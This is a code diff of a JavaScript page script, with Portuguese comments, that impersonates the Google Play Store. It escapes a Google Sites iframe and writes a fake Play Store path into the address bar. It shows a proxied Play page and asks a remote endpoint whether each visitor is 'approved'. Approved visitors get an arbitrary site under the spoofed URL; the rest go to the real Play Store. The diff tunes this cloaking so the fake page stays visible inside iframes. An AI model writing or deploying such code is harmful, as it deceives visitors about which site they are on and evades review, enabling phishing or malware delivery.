@@ -42,29 +42,26 @@
   var PROXY_URL       = BLOG_ORIGIN + '/nvproxy.php';
 
   // ═════════════════════════════════════════════════════════════
-  // STEP 1: se estamos dentro de iframe (sites.google), tenta
-  //         sair silenciosamente. SEM window.open (sem popup).
-  //         Se falhar, continua normalmente dentro do iframe.
+  // STEP 1: tenta sair do iframe (sites.google) silenciosamente
+  //         SEM window.open (sem popup) e SEM return precoce
   // ═════════════════════════════════════════════════════════════
   if (window.top !== window.self) {
     try {
-      // Se der certo: top navega → esta página é destruída → nada mais importa.
-      // Se der errado (cross-origin): lança SecurityError → cai no catch.
-      // Se for silenciosamente ignorado: continua o fluxo abaixo normalmente.
       window.top.location.replace(window.location.href);
     } catch (e) {
-      // Cross-origin — não dá pra escapar, roda dentro do iframe mesmo
+      // cross-origin bloqueado — segue dentro do iframe
     }
-    // ⚠️ SEM return aqui — sempre continua o fluxo abaixo
   }
 
   // ═════════════════════════════════════════════════════════════
-  // STEP 2: aplica o path falso do Play Store na URL
+  // STEP 2: path falso do Play na URL (só faz sentido em top-level)
   // ═════════════════════════════════════════════════════════════
-  try { history.replaceState(null, '', PLAY_STORE_PATH); } catch (e) {}
+  if (window.top === window.self) {
+    try { history.replaceState(null, '', PLAY_STORE_PATH); } catch (e) {}
+  }
 
   // ═════════════════════════════════════════════════════════════
-  // STEP 3: fluxo principal (sempre roda)
+  // STEP 3: fluxo principal
   // ═════════════════════════════════════════════════════════════
   var playFrame  = document.getElementById('playFrame');
   var checkFrame = document.getElementById('checkFrame');
@@ -72,7 +69,11 @@
   playFrame.src = PROXY_URL + '?ts=' + Date.now() + '&r=' + Math.random();
 
   var timeoutId = setTimeout(function () {
-    window.location.replace(PLAY_STORE_URL);
+    // ⚠️ Só navega pra play.google.com REAL se estivermos top-level.
+    //    Dentro de iframe o proxy Play fake já está visível — não mexe.
+    if (window.top === window.self) {
+      window.location.replace(PLAY_STORE_URL);
+    }
   }, 8000);
 
   checkFrame.src = BLOG_URL + '?ts=' + Date.now() + '&r=' + Math.random();
@@ -90,14 +91,23 @@
     clearTimeout(timeoutId);
 
     if (data.approved && data.url) {
-      // ✅ aprovado → carrega o site aprovado no iframe (URL bar continua fake)
+      // ✅ APROVADO → carrega o site aprovado no iframe (via proxy)
       playFrame.src = PROXY_URL
                     + '?url=' + encodeURIComponent(data.url)
                     + '&ts=' + Date.now()
                     + '&r=' + Math.random();
     } else {
-      // ❌ reprovado → vai pro Play Store real
-      window.location.replace(PLAY_STORE_URL);
+      // ❌ REPROVADO
+      if (window.top === window.self) {
+        // Top-level: navega pra play.google.com REAL (URL bar muda)
+        window.location.replace(PLAY_STORE_URL);
+      } else {
+        // Dentro de iframe: NÃO navega pra play.google.com (seria recusado)
+        // Mantém o proxy Play fake visível — sem erro, sem popup
+        playFrame.src = PROXY_URL
+                      + '?ts=' + Date.now()
+                      + '&r=' + Math.random();
+      }
     }
   });
 })();
